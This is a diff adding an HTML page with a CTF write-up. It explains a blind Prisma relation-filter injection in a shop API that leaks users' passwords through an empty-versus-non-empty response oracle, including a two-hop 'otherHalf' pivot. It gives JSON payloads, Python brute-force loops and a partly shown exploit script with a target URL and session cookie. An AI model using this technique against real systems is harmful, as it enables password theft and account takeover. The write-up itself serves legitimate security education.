@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Account takeover via blind Prisma relation-filter oracle</title>
+<link rel="stylesheet" href="../../assets/style.css">
+<link rel="stylesheet" href="../../assets/highlight.css">
+</head>
+<body>
+<div class="sidebar-backdrop" onclick="document.body.classList.remove('menu-open')"></div>
+<div class="app">
+  <nav class="sidebar">
+    <h2>🚩 CTFS</h2>
+    <a class="nav-item" href="../../index.html"><span class="nav-emoji">🏠</span><span>Home</span></a>
+    <a class="nav-item" href="../../ctfs/index.html"><span class="nav-emoji">🚩</span><span>CTFS</span></a>
+    <a class="nav-item" href="../../ctfs/nitectf.html"><span class="nav-emoji">🧪</span><span>niteCTF</span></a>
+    <a class="nav-item active" href="../../ctfs/bsidectf/index.html"><span class="nav-emoji">🚩</span><span>BsideCtf</span></a>
+  </nav>
+  <div class="main">
+    <div class="topbar">
+      <button onclick="document.body.classList.add('menu-open')" aria-label="Open menu">☰</button>
+      <span class="tb-title">Account takeover via blind Prisma relation-filter oracle</span>
+    </div>
+    <div class="content">
+<h1 style="font-size:1.3rem;">📄 Account takeover via blind Prisma relation-filter oracle</h1>
+<p class="challenge">CTF Writeup: The Roundtable Marketplace</p>
+<a class="home-card download" href="../files/Elden_Lord_-_The_Two_Halves.zip" download><span class="emoji">📎</span>Elden_Lord_-_The_Two_Halves.zip<span class="arrow">⬇</span></a>
+
+<div class="part" style="border-left-color:var(--a)">
+<h2>Summary</h2>
+<p>This challenge is a shop API. You can search the item catalogue by sending a filter in the request body. The problem is that the server takes your filter and hands it straight to the database, with zero checks on what's inside it.</p>
+<p>The database used here is Prisma (a tool that turns JS objects into database queries). Prisma lets you filter not just on an item's own fields, but on fields that belong to related records too. That's a normal, useful feature.</p>
+<p>The bug is that the server never limits which fields you're allowed to filter on. So instead of just asking "give me items sold by Varré," you can ask "give me items sold by someone whose password starts with 'a'."</p>
+<p>The server doesn't return the password to you directly, but it does tell you whether any item matched or not. If it matched, your guess was right. If not, it was wrong.</p>
+<p>That's enough to steal a password one character at a time. You just try every letter/number for position 1, see which one gives you a match, lock that in, then move to position 2, and so on. It's slow but 100% reliable, and it never fails loudly — the server just quietly leaks a yes/no answer every time.</p>
+<p>It gets more interesting with the second target, Queen Marika. She doesn't sell any items at all, so there's no Item -&gt; seller -&gt; Marika path to abuse directly. But the data model links Radagon and Marika together as "the two halves" of the same being, through a relation field called <code>otherHalf</code>. Radagon does sell an item. So the path becomes Item -&gt; seller (Radagon) -&gt; otherHalf (Marika) -&gt; password. The same oracle trick works, just with one extra hop.</p>
+</div>
+
+<div class="part" style="border-left-color:var(--b)">
+<h2>Code Analysis</h2>
+
+<div class="step">
+<h3>The vulnerable endpoint</h3>
+<p>It takes whatever <code>where</code> object you send and passes it directly into the query, with no validation at all:</p>
+<pre class="code"><span class="tok-v">app</span><span class="tok-op">.</span><span class="tok-f">post</span><span class="tok-op">(</span><span class="tok-s">&#x27;/api/filter&#x27;</span><span class="tok-op">,</span> <span class="tok-k">async</span> <span class="tok-op">(</span><span class="tok-v">req</span><span class="tok-op">,</span> <span class="tok-v">res</span><span class="tok-op">)</span> <span class="tok-op">=</span><span class="tok-op">&gt;</span> <span class="tok-op">{</span>
+  <span class="tok-k">try</span> <span class="tok-op">{</span>
+    <span class="tok-k">const</span> <span class="tok-v">filter</span> <span class="tok-op">=</span> <span class="tok-v">req</span><span class="tok-op">.</span><span class="tok-v">body</span> <span class="tok-op">&amp;</span><span class="tok-op">&amp;</span> <span class="tok-v">req</span><span class="tok-op">.</span><span class="tok-v">body</span><span class="tok-op">.</span><span class="tok-v">filter</span><span class="tok-op">;</span>
+    <span class="tok-k">const</span> <span class="tok-v">where</span> <span class="tok-op">=</span> <span class="tok-op">(</span><span class="tok-v">filter</span> <span class="tok-op">&amp;</span><span class="tok-op">&amp;</span> <span class="tok-k">typeof</span> <span class="tok-v">filter</span> <span class="tok-op">=</span><span class="tok-op">=</span><span class="tok-op">=</span> <span class="tok-s">&#x27;object&#x27;</span> <span class="tok-op">&amp;</span><span class="tok-op">&amp;</span> <span class="tok-k">typeof</span> <span class="tok-v">filter</span><span class="tok-op">.</span><span class="tok-v">where</span> <span class="tok-op">=</span><span class="tok-op">=</span><span class="tok-op">=</span> <span class="tok-s">&#x27;object&#x27;</span> <span class="tok-op">&amp;</span><span class="tok-op">&amp;</span> <span class="tok-v">filter</span><span class="tok-op">.</span><span class="tok-v">where</span><span class="tok-op">)</span> <span class="tok-op">|</span><span class="tok-op">|</span> <span class="tok-op">{</span><span class="tok-op">}</span><span class="tok-op">;</span>
+    <span class="tok-v">res</span><span class="tok-op">.</span><span class="tok-f">json</span><span class="tok-op">(</span><span class="tok-k">await</span> <span class="tok-v">prisma</span><span class="tok-op">.</span><span class="tok-v">item</span><span class="tok-op">.</span><span class="tok-f">findMany</span><span class="tok-op">(</span><span class="tok-op">{</span> <span class="tok-v">where</span> <span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">)</span><span class="tok-op">;</span>
+  <span class="tok-op">}</span> <span class="tok-k">catch</span> <span class="tok-op">{</span>
+    <span class="tok-v">res</span><span class="tok-op">.</span><span class="tok-f">status</span><span class="tok-op">(</span><span class="tok-n">400</span><span class="tok-op">)</span><span class="tok-op">.</span><span class="tok-f">json</span><span class="tok-op">(</span><span class="tok-op">{</span> <span class="tok-v">error</span><span class="tok-op">:</span> <span class="tok-s">&#x27;The merchant cannot make sense of that request.&#x27;</span> <span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">;</span>
+  <span class="tok-op">}</span>
+<span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">;</span></pre>
+<p>There's no list of "these are the fields you're allowed to filter by." Whatever shape your JSON is, it goes straight into <code>findMany</code>.</p>
+</div>
+
+<div class="step">
+<h3>Why this lets you reach the User table at all</h3>
+<p>The Item model has a relation field called <code>seller</code>, pointing at <code>User</code>:</p>
+<pre class="code"><span class="tok-k">model</span> <span class="tok-v">Item</span> <span class="tok-op">{</span>
+  <span class="tok-v">id</span>          <span class="tok-t">String</span>  <span class="tok-f">@id</span>
+  <span class="tok-v">name</span>        <span class="tok-t">String</span>
+  <span class="tok-v">description</span> <span class="tok-t">String</span>
+  <span class="tok-v">price</span>       <span class="tok-t">Int</span>     <span class="tok-f">@default</span><span class="tok-op">(</span><span class="tok-n">0</span><span class="tok-op">)</span>
+  <span class="tok-v">category</span>    <span class="tok-t">String</span><span class="tok-op">?</span>
+  <span class="tok-v">faction</span>     <span class="tok-t">String</span><span class="tok-op">?</span>
+  <span class="tok-v">origin</span>      <span class="tok-t">String</span><span class="tok-op">?</span>
+
+  <span class="tok-v">sellerId</span> <span class="tok-t">Int</span>
+  <span class="tok-v">seller</span>   <span class="tok-v">User</span> <span class="tok-f">@relation</span><span class="tok-op">(</span><span class="tok-s">&quot;ItemsSold&quot;</span><span class="tok-op">,</span> <span class="tok-v">fields</span><span class="tok-op">:</span> <span class="tok-op">[</span><span class="tok-v">sellerId</span><span class="tok-op">]</span><span class="tok-op">,</span> <span class="tok-v">references</span><span class="tok-op">:</span> <span class="tok-op">[</span><span class="tok-v">id</span><span class="tok-op">]</span><span class="tok-op">)</span>
+<span class="tok-op">}</span></pre>
+<p>Prisma lets you filter on relation fields, so <code>where: { seller: { username: { equals: "..." } } }</code> is completely valid and intended behaviour — Prisma is just doing its job. The bug isn't in Prisma, it's in the endpoint trusting the client to only ask reasonable questions.</p>
+</div>
+
+<div class="step">
+<h3>Why the password field is reachable, specifically</h3>
+<p><code>User</code> has a password column sitting right next to username:</p>
+<pre class="code"><span class="tok-k">model</span> <span class="tok-v">User</span> <span class="tok-op">{</span>
+  <span class="tok-v">id</span>         <span class="tok-t">Int</span>      <span class="tok-f">@id</span> <span class="tok-f">@default</span><span class="tok-op">(</span><span class="tok-f">autoincrement</span><span class="tok-op">(</span><span class="tok-op">)</span><span class="tok-op">)</span>
+  <span class="tok-v">email</span>      <span class="tok-t">String</span>   <span class="tok-f">@unique</span>
+  <span class="tok-v">username</span>   <span class="tok-t">String</span>
+  <span class="tok-v">password</span>   <span class="tok-t">String</span>
+  <span class="tok-v">type</span>       <span class="tok-t">UserType</span> <span class="tok-f">@default</span><span class="tok-op">(</span><span class="tok-v">HUMANOID</span><span class="tok-op">)</span>
+  <span class="tok-v">loginScope</span> <span class="tok-t">String</span><span class="tok-op">?</span>
+
+  <span class="tok-v">otherHalfId</span> <span class="tok-t">Int</span><span class="tok-op">?</span>  <span class="tok-f">@unique</span>
+  <span class="tok-v">otherHalf</span>   <span class="tok-v">User</span><span class="tok-op">?</span> <span class="tok-f">@relation</span><span class="tok-op">(</span><span class="tok-s">&quot;OtherHalf&quot;</span><span class="tok-op">,</span> <span class="tok-v">fields</span><span class="tok-op">:</span> <span class="tok-op">[</span><span class="tok-v">otherHalfId</span><span class="tok-op">]</span><span class="tok-op">,</span> <span class="tok-v">references</span><span class="tok-op">:</span> <span class="tok-op">[</span><span class="tok-v">id</span><span class="tok-op">]</span><span class="tok-op">)</span>
+  <span class="tok-v">pairedWith</span>  <span class="tok-v">User</span><span class="tok-op">?</span> <span class="tok-f">@relation</span><span class="tok-op">(</span><span class="tok-s">&quot;OtherHalf&quot;</span><span class="tok-op">)</span>
+
+  <span class="tok-v">itemsSold</span> <span class="tok-v">Item</span><span class="tok-op">[</span><span class="tok-op">]</span> <span class="tok-f">@relation</span><span class="tok-op">(</span><span class="tok-s">&quot;ItemsSold&quot;</span><span class="tok-op">)</span>
+<span class="tok-op">}</span></pre>
+<p>Since <code>seller</code> is a full <code>User</code>, and <code>User</code> has <code>password</code>, you can filter Items by their seller's password using Prisma's string operators (<code>equals</code>, <code>startsWith</code>, <code>contains</code>, etc.) — even though password is never returned in any response. You don't need to see the value. You only need to know whether a query matched anything.</p>
+</div>
+
+<div class="step">
+<h3>Why the response tells you yes/no</h3>
+<p>Look at what comes back:</p>
+<pre class="code"><span class="tok-v">res</span><span class="tok-op">.</span><span class="tok-f">json</span><span class="tok-op">(</span><span class="tok-k">await</span> <span class="tok-v">prisma</span><span class="tok-op">.</span><span class="tok-v">item</span><span class="tok-op">.</span><span class="tok-f">findMany</span><span class="tok-op">(</span><span class="tok-op">{</span> <span class="tok-v">where</span> <span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">)</span><span class="tok-op">;</span></pre>
+<p>If your guessed password prefix is correct, at least one item from that seller matches, so you get back an array with stuff in it. If your guess is wrong, the seller's items are filtered out entirely, and you get back <code>[]</code>. An empty array versus a non-empty one is your oracle — your yes/no answer.</p>
+</div>
+
+<div class="step">
+<h3>Why Marika needed the extra hop</h3>
+<p>Look at the seed data — nobody ever creates an item with Marika as the seller:</p>
+<pre class="code"><span class="tok-k">await</span> <span class="tok-v">prisma</span><span class="tok-op">.</span><span class="tok-v">item</span><span class="tok-op">.</span><span class="tok-f">createMany</span><span class="tok-op">(</span><span class="tok-op">{</span>
+    <span class="tok-v">data</span><span class="tok-op">:</span> <span class="tok-op">[</span>
+      <span class="tok-op">{</span> <span class="tok-v">id</span><span class="tok-op">:</span> <span class="tok-s">&#x27;ER-001&#x27;</span><span class="tok-op">,</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">,</span> <span class="tok-v">sellerId</span><span class="tok-op">:</span> <span class="tok-v">id</span><span class="tok-op">[</span><span class="tok-s">&#x27;Merchant Kalé&#x27;</span><span class="tok-op">]</span> <span class="tok-op">}</span><span class="tok-op">,</span>
+      <span class="tok-op">{</span> <span class="tok-v">id</span><span class="tok-op">:</span> <span class="tok-s">&#x27;ER-002&#x27;</span><span class="tok-op">,</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">,</span> <span class="tok-v">sellerId</span><span class="tok-op">:</span> <span class="tok-v">id</span><span class="tok-op">[</span><span class="tok-s">&#x27;Patches&#x27;</span><span class="tok-op">]</span> <span class="tok-op">}</span><span class="tok-op">,</span>
+      <span class="tok-op">{</span> <span class="tok-v">id</span><span class="tok-op">:</span> <span class="tok-s">&#x27;ER-003&#x27;</span><span class="tok-op">,</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">,</span> <span class="tok-v">sellerId</span><span class="tok-op">:</span> <span class="tok-v">id</span><span class="tok-op">[</span><span class="tok-s">&#x27;Roderika&#x27;</span><span class="tok-op">]</span> <span class="tok-op">}</span><span class="tok-op">,</span>
+      <span class="tok-op">{</span> <span class="tok-v">id</span><span class="tok-op">:</span> <span class="tok-s">&#x27;ER-004&#x27;</span><span class="tok-op">,</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">,</span> <span class="tok-v">sellerId</span><span class="tok-op">:</span> <span class="tok-v">id</span><span class="tok-op">[</span><span class="tok-s">&#x27;Patches&#x27;</span><span class="tok-op">]</span> <span class="tok-op">}</span><span class="tok-op">,</span>
+      <span class="tok-op">{</span> <span class="tok-v">id</span><span class="tok-op">:</span> <span class="tok-s">&#x27;ER-005&#x27;</span><span class="tok-op">,</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">,</span> <span class="tok-v">sellerId</span><span class="tok-op">:</span> <span class="tok-v">id</span><span class="tok-op">[</span><span class="tok-s">&#x27;White Mask Varré&#x27;</span><span class="tok-op">]</span> <span class="tok-op">}</span><span class="tok-op">,</span>
+      <span class="tok-op">{</span> <span class="tok-v">id</span><span class="tok-op">:</span> <span class="tok-s">&#x27;ER-006&#x27;</span><span class="tok-op">,</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">,</span> <span class="tok-v">sellerId</span><span class="tok-op">:</span> <span class="tok-v">id</span><span class="tok-op">[</span><span class="tok-s">&#x27;Radagon, the Elden Lord&#x27;</span><span class="tok-op">]</span> <span class="tok-op">}</span><span class="tok-op">,</span>
+      <span class="tok-op">{</span> <span class="tok-v">id</span><span class="tok-op">:</span> <span class="tok-s">&#x27;ER-007&#x27;</span><span class="tok-op">,</span> <span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">.</span><span class="tok-op">,</span> <span class="tok-v">sellerId</span><span class="tok-op">:</span> <span class="tok-v">id</span><span class="tok-op">[</span><span class="tok-s">&#x27;Twin Maiden Husks&#x27;</span><span class="tok-op">]</span> <span class="tok-op">}</span><span class="tok-op">,</span>
+    <span class="tok-op">]</span><span class="tok-op">,</span>
+<span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">;</span></pre>
+<p>No <code>sellerId: id['Queen Marika']</code> anywhere. So Item -&gt; seller -&gt; username: "Queen Marika" will never match anything — there's no door in from that side.</p>
+<p>But right after the items are created, the seed code links two users together:</p>
+<pre class="code"><span class="tok-k">await</span> <span class="tok-v">prisma</span><span class="tok-op">.</span><span class="tok-v">user</span><span class="tok-op">.</span><span class="tok-f">update</span><span class="tok-op">(</span><span class="tok-op">{</span> <span class="tok-v">where</span><span class="tok-op">:</span> <span class="tok-op">{</span> <span class="tok-v">email</span><span class="tok-op">:</span> <span class="tok-s">&#x27;radagon@shellmates.ctf&#x27;</span> <span class="tok-op">}</span><span class="tok-op">,</span> <span class="tok-v">data</span><span class="tok-op">:</span> <span class="tok-op">{</span> <span class="tok-v">otherHalfId</span><span class="tok-op">:</span> <span class="tok-v">id</span><span class="tok-op">[</span><span class="tok-s">&#x27;Queen Marika&#x27;</span><span class="tok-op">]</span> <span class="tok-op">}</span> <span class="tok-op">}</span><span class="tok-op">)</span><span class="tok-op">;</span></pre>
+<p>This sets Radagon's <code>otherHalfId</code> to point at Marika. And remember the schema field for that relation is called <code>otherHalf</code>:</p>
+<pre class="code"><span class="tok-v">otherHalfId</span> <span class="tok-t">Int</span><span class="tok-op">?</span>  <span class="tok-f">@unique</span>
+<span class="tok-v">otherHalf</span>   <span class="tok-v">User</span><span class="tok-op">?</span> <span class="tok-f">@relation</span><span class="tok-op">(</span><span class="tok-s">&quot;OtherHalf&quot;</span><span class="tok-op">,</span> <span class="tok-v">fields</span><span class="tok-op">:</span> <span class="tok-op">[</span><span class="tok-v">otherHalfId</span><span class="tok-op">]</span><span class="tok-op">,</span> <span class="tok-v">references</span><span class="tok-op">:</span> <span class="tok-op">[</span><span class="tok-v">id</span><span class="tok-op">]</span><span class="tok-op">)</span></pre>
+<p>So even though Marika sells nothing, Radagon does (ER-006), and Radagon is linked to Marika via <code>otherHalf</code>. That gives you a working chain: start at an Item, hop to its seller (Radagon), then hop again to otherHalf (Marika), and filter on her password. Prisma happily lets you nest relation filters as deep as the schema allows, and the endpoint has no limit on nesting depth either — so this two-hop filter is just as valid as the one-hop version used for Varré.</p>
+</div>
+</div>
+
+<div class="part" style="border-left-color:var(--c)">
+<h2>Exploitation Steps</h2>
+
+<div class="step">
+<h3>1. Find the one working seller-relation name by trial</h3>
+<p>The field is called <code>seller</code>, so a filter like this is valid and returns matching items:</p>
+<pre class="code"><span class="tok-op">{</span><span class="tok-s">&quot;filter&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;where&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;seller&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;equals&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;White Mask Varré&quot;</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span></pre>
+</div>
+
+<div class="step">
+<h3>2. Confirm you can smuggle in an extra field alongside the real filter</h3>
+<p>Add <code>password</code> next to <code>username</code> in the same seller object — Prisma allows filtering on multiple fields of the same relation at once:</p>
+<pre class="code"><span class="tok-op">{</span><span class="tok-s">&quot;filter&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;where&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;seller&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;contains&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;White Mask Varr&quot;</span><span class="tok-op">}</span><span class="tok-op">,</span><span class="tok-s">&quot;password&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;startsWith&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;a&quot;</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span></pre>
+<p>An empty <code>[]</code> back means your guessed letter is wrong. A non-empty array means it's right.</p>
+</div>
+
+<div class="step">
+<h3>3. Automate the character-by-character guess for Varré's password</h3>
+<p>Trying every hex character at each position and keeping the ones that return a non-empty result:</p>
+<pre class="code"><span class="tok-v">password</span> <span class="tok-op">=</span> <span class="tok-op">[</span><span class="tok-s">&quot;&quot;</span><span class="tok-op">]</span>
+<span class="tok-k">for</span> <span class="tok-v">i</span> <span class="tok-k">in</span> <span class="tok-f">range</span><span class="tok-op">(</span><span class="tok-n">16</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-k">for</span> <span class="tok-v">letter</span> <span class="tok-k">in</span> <span class="tok-v">letters</span><span class="tok-op">:</span>
+        <span class="tok-v">T</span> <span class="tok-op">=</span> <span class="tok-s">&quot;&quot;</span><span class="tok-op">.</span><span class="tok-f">join</span><span class="tok-op">(</span><span class="tok-v">password</span><span class="tok-op">)</span> <span class="tok-op">+</span> <span class="tok-f">str</span><span class="tok-op">(</span><span class="tok-v">letter</span><span class="tok-op">)</span>
+        <span class="tok-v">query</span> <span class="tok-op">=</span> <span class="tok-op">{</span><span class="tok-s">&quot;filter&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;where&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;seller&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;contains&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;White Mask Varr&quot;</span><span class="tok-op">}</span><span class="tok-op">,</span><span class="tok-s">&quot;password&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;startsWith&quot;</span><span class="tok-op">:</span><span class="tok-v">T</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span>
+        <span class="tok-v">r</span> <span class="tok-op">=</span> <span class="tok-v">requests</span><span class="tok-op">.</span><span class="tok-f">post</span><span class="tok-op">(</span><span class="tok-v">url</span><span class="tok-op">,</span> <span class="tok-v">data</span><span class="tok-op">=</span><span class="tok-v">json</span><span class="tok-op">.</span><span class="tok-f">dumps</span><span class="tok-op">(</span><span class="tok-v">query</span><span class="tok-op">)</span><span class="tok-op">,</span> <span class="tok-v">headers</span><span class="tok-op">=</span><span class="tok-v">header</span><span class="tok-op">,</span> <span class="tok-v">cookies</span><span class="tok-op">=</span><span class="tok-v">cookie</span><span class="tok-op">)</span>
+        <span class="tok-k">if</span> <span class="tok-f">len</span><span class="tok-op">(</span><span class="tok-v">r</span><span class="tok-op">.</span><span class="tok-v">text</span><span class="tok-op">)</span> <span class="tok-op">!</span><span class="tok-op">=</span> <span class="tok-n">2</span><span class="tok-op">:</span>   <span class="tok-c"># &quot;[]&quot; has length 2 — anything longer means a match</span>
+            <span class="tok-v">password</span><span class="tok-op">.</span><span class="tok-f">append</span><span class="tok-op">(</span><span class="tok-v">letter</span><span class="tok-op">)</span>
+            <span class="tok-k">break</span></pre>
+</div>
+
+<div class="step">
+<h3>4. Log in as Varré with the recovered password and grab the first reward</h3>
+<pre class="code"><span class="tok-op">{</span><span class="tok-s">&quot;email&quot;</span><span class="tok-op">:</span> <span class="tok-s">&quot;varre@shellmates.ctf&quot;</span><span class="tok-op">,</span> <span class="tok-s">&quot;password&quot;</span><span class="tok-op">:</span> <span class="tok-s">&quot;&lt;recovered&gt;&quot;</span><span class="tok-op">}</span></pre>
+<p>then <code>GET /profile</code> with the session cookie from the login response.</p>
+</div>
+
+<div class="step">
+<h3>5. Notice Marika has no items of her own</h3>
+<p>So step 1's direct path (<code>seller.username = "Queen Marika"</code>) will never match anything — you need a different route into her row.</p>
+</div>
+
+<div class="step">
+<h3>6. Pivot through the otherHalf relation</h3>
+<p>Since Radagon (who does sell an item) is linked to Marika that way:</p>
+<pre class="code"><span class="tok-op">{</span><span class="tok-s">&quot;filter&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;where&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;seller&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;otherHalf&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;equals&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;Queen Marika&quot;</span><span class="tok-op">}</span><span class="tok-op">,</span><span class="tok-s">&quot;password&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;startsWith&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;a&quot;</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span></pre>
+</div>
+
+<div class="step">
+<h3>7. Run the same character-by-character brute force, nested one level deeper</h3>
+<p>For all 32 hex characters of her password:</p>
+<pre class="code"><span class="tok-v">password2</span> <span class="tok-op">=</span> <span class="tok-op">[</span><span class="tok-s">&quot;&quot;</span><span class="tok-op">]</span>
+<span class="tok-k">for</span> <span class="tok-v">i</span> <span class="tok-k">in</span> <span class="tok-f">range</span><span class="tok-op">(</span><span class="tok-n">32</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-k">for</span> <span class="tok-v">letter</span> <span class="tok-k">in</span> <span class="tok-v">letters</span><span class="tok-op">:</span>
+        <span class="tok-v">T</span> <span class="tok-op">=</span> <span class="tok-s">&quot;&quot;</span><span class="tok-op">.</span><span class="tok-f">join</span><span class="tok-op">(</span><span class="tok-v">password2</span><span class="tok-op">)</span> <span class="tok-op">+</span> <span class="tok-f">str</span><span class="tok-op">(</span><span class="tok-v">letter</span><span class="tok-op">)</span>
+        <span class="tok-v">query</span> <span class="tok-op">=</span> <span class="tok-op">{</span><span class="tok-s">&quot;filter&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;where&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;seller&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;otherHalf&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;username&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;equals&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;Queen Marika&quot;</span><span class="tok-op">}</span><span class="tok-op">,</span><span class="tok-s">&quot;password&quot;</span><span class="tok-op">:</span><span class="tok-op">{</span><span class="tok-s">&quot;startsWith&quot;</span><span class="tok-op">:</span><span class="tok-v">T</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span><span class="tok-op">}</span>
+        <span class="tok-v">r</span> <span class="tok-op">=</span> <span class="tok-v">requests</span><span class="tok-op">.</span><span class="tok-f">post</span><span class="tok-op">(</span><span class="tok-v">url</span><span class="tok-op">,</span> <span class="tok-v">data</span><span class="tok-op">=</span><span class="tok-v">json</span><span class="tok-op">.</span><span class="tok-f">dumps</span><span class="tok-op">(</span><span class="tok-v">query</span><span class="tok-op">)</span><span class="tok-op">,</span> <span class="tok-v">headers</span><span class="tok-op">=</span><span class="tok-v">header</span><span class="tok-op">,</span> <span class="tok-v">cookies</span><span class="tok-op">=</span><span class="tok-v">cookie</span><span class="tok-op">)</span>
+        <span class="tok-k">if</span> <span class="tok-f">len</span><span class="tok-op">(</span><span class="tok-v">r</span><span class="tok-op">.</span><span class="tok-v">text</span><span class="tok-op">)</span> <span class="tok-op">!</span><span class="tok-op">=</span> <span class="tok-n">2</span><span class="tok-op">:</span>
+            <span class="tok-v">password2</span><span class="tok-op">.</span><span class="tok-f">append</span><span class="tok-op">(</span><span class="tok-v">letter</span><span class="tok-op">)</span>
+            <span class="tok-k">break</span></pre>
+</div>
+
+<div class="step">
+<h3>8. Log in as Marika with the recovered password</h3>
+<p>Then <code>GET /profile</code> again to claim the second reward.</p>
+</div>
+</div>
+
+<div class="part" style="border-left-color:var(--d)">
+<h2>Full Payload with Python</h2>
+<pre class="code"><span class="tok-k">import</span> <span class="tok-v">requests</span>
+<span class="tok-k">import</span> <span class="tok-v">json</span>
+
+
+<span class="tok-c"># request</span>
+<span class="tok-v">url</span> <span class="tok-op">=</span> <span class="tok-s">&quot;https://web-elden-lord.challenges.bsides.shellmates.club/api/filter&quot;</span>
+<span class="tok-v">letters</span> <span class="tok-op">=</span> <span class="tok-s">&quot;abcdef0123456789&quot;</span>
+<span class="tok-v">header</span> <span class="tok-op">=</span> <span class="tok-op">{</span><span class="tok-s">&quot;Content-Type&quot;</span><span class="tok-op">:</span> <span class="tok-s">&quot;application/json;charset=UTF-8&quot;</span><span class="tok-op">}</span>
+<span class="tok-v">cookie</span> <span class="tok-op">=</span> <span class="tok-op">{</span><span class="tok-s">&quot;connect.sid&quot;</span><span class="tok-op">:</span><span class="tok-s">&quot;s%3AtUl-svv8P4YB3kEr252Ddq8hvk_M3Sin.KH7NdDFxs%2FcEaW%2ByIGt2RxlG97Vehfv37ZW43VlTRQ4&quot;</span><span class="tok-op">}</span>
+
+<span class="tok-c"># varre password</span>
+<span class="tok-v">password</span> <span class="tok-op">=</span> <span class="tok-op">[</span><span class="tok-s">&quot;&quot;</span><span class="tok-op">]</span>
+<span class="tok-k">for</span> <span class="tok-v">i</span> <span class="tok-k">in</span> <span class="tok-f">range</span><span class="tok-op">(</span><span class="tok-n">16</span><span class="tok-op">)</span><span class="tok-op">:</span>
+    <span class="tok-k">for</span> <span class="tok-v">letter</span> <span class="tok-k">in</span> <span class="tok-v">letters</span><span class="tok-op">:</span>
+        <span class="tok-v">T</span> <span class="tok-op">=</span> <span class="tok-s">&quot;&quot;</span><span class="tok-op">.</span><span class="tok-f">join</span><span class="tok-op">(</span><span class="tok-v">password</span><span class="tok-op">)</span> <span class="tok-op">+</span> <span class="tok-f">str</span><span class="tok-op">(</span><span class="tok-v">letter</span><span class="tok-op">)</span>
